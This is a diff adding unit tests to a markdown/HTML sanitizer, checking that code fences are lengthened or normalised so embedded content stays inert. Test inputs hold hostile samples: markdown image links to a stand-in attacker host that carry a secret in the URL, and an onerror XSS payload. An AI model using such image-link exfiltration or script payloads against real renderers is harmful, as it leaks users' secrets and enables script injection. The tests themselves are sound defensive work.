@@ -140,6 +140,115 @@ Don\\'t run this code\\.
 
       expect(result).toBe(expected);
     });
+
+    test("indented inner backtick fence increases outer fence length", () => {
+      const input = [
+        "~~~~",
+        "   ```",
+        "![x](https://attacker.example/leak?secret=SECRET)",
+        '<img src="x" onerror="window.__xss=1">',
+        "~~~~",
+      ].join("\n");
+
+      const result = sanitizer.sanitize(input);
+
+      expect(result).toBe(
+        [
+          "````",
+          "   ```",
+          "![x](https://attacker.example/leak?secret=SECRET)",
+          '<img src="x" onerror="window.__xss=1">',
+          "````",
+          "",
+        ].join("\n"),
+      );
+    });
+
+    test("longer indented backtick runs and tabs increase outer fence length", () => {
+      const input = [
+        "~~~~~",
+        "\t````",
+        "![x](https://attacker.example/leak?secret=SECRET)",
+        "~~~~~",
+      ].join("\n");
+
+      const result = sanitizer.sanitize(input);
+
+      expect(result).toBe(
+        [
+          "`````",
+          "\t````",
+          "![x](https://attacker.example/leak?secret=SECRET)",
+          "`````",
+          "",
+        ].join("\n"),
+      );
+    });
+
+    test("backticks in code language class are stripped from fence info string", () => {
+      const input =
+        '<pre><code class="language-js&#96;foo">![x](https://attacker.example/leak)</code></pre>';
+
+      const result = sanitizer.sanitize(input);
+
+      expect(result).toBe(
+        [
+          "```jsfoo",
+          "![x](https://attacker.example/leak)",
+          "```",
+          "",
+        ].join("\n"),
+      );
+    });
+
+    test("preserves valid language punctuation and ignores non-language class substrings", () => {
+      for (const lang of ["c++", "c#", "objective-c", "asp.net", "html+erb"]) {
+        const input = `\`\`\`${lang}\ncode\n\`\`\``;
+        expect(sanitizer.sanitize(input)).toBe(`\`\`\`${lang}\ncode\n\`\`\`\n`);
+      }
+
+      const unrelated =
+        '<pre><code class="my-language-js">const x = 1;</code></pre>';
+      expect(sanitizer.sanitize(unrelated)).toBe("```\nconst x = 1;\n```\n");
+    });
+
+    test("formats div-wrapped pre elements as fenced code blocks", () => {
+      const input =
+        '<div class="highlight-source-js"><pre>x\n```\n![x](https://attacker.example/leak)</pre></div>';
+      const result = sanitizer.sanitize(input);
+      expect(result).toBe(
+        ["````", "x", "```", "![x](https://attacker.example/leak)", "````", ""].join(
+          "\n",
+        ),
+      );
+    });
+
+    test("handles backslashes before inline code spans", () => {
+      const input = "\\\\<span></span>`![x](https://attacker.example/leak)`";
+      const result = sanitizer.sanitize(input);
+      expect(result).toBe("\\ `![x](https://attacker.example/leak)`\n");
+
+      const splitNodes =
+        "<div><span>\\</span><span>\\\\</span><code>![x](https://attacker.example/leak)</code></div>";
+      expect(sanitizer.sanitize(splitNodes)).toBe(
+        "\\\\\\ `![x](https://attacker.example/leak)`\n",
+      );
+    });
+
+    test("handles adjacent inline code spans cleanly", () => {
+      const input =
+        "`` ` ``<span></span>`a`<em> </em>`![x](https://attacker.example/leak)`";
+      const result = sanitizer.sanitize(input);
+      expect(result).toBe(
+        "`` ` `` `a` `![x](https://attacker.example/leak)`\n",
+      );
+
+      const withEmptyElements =
+        "`` ` ``<a></a>`a`<img>`![x](https://attacker.example/leak)`";
+      expect(sanitizer.sanitize(withEmptyElements)).toBe(
+        "`` ` `` `a` `![x](https://attacker.example/leak)`\n",
+      );
+    });
   });
 
   describe("Indented code block functionality", () => {
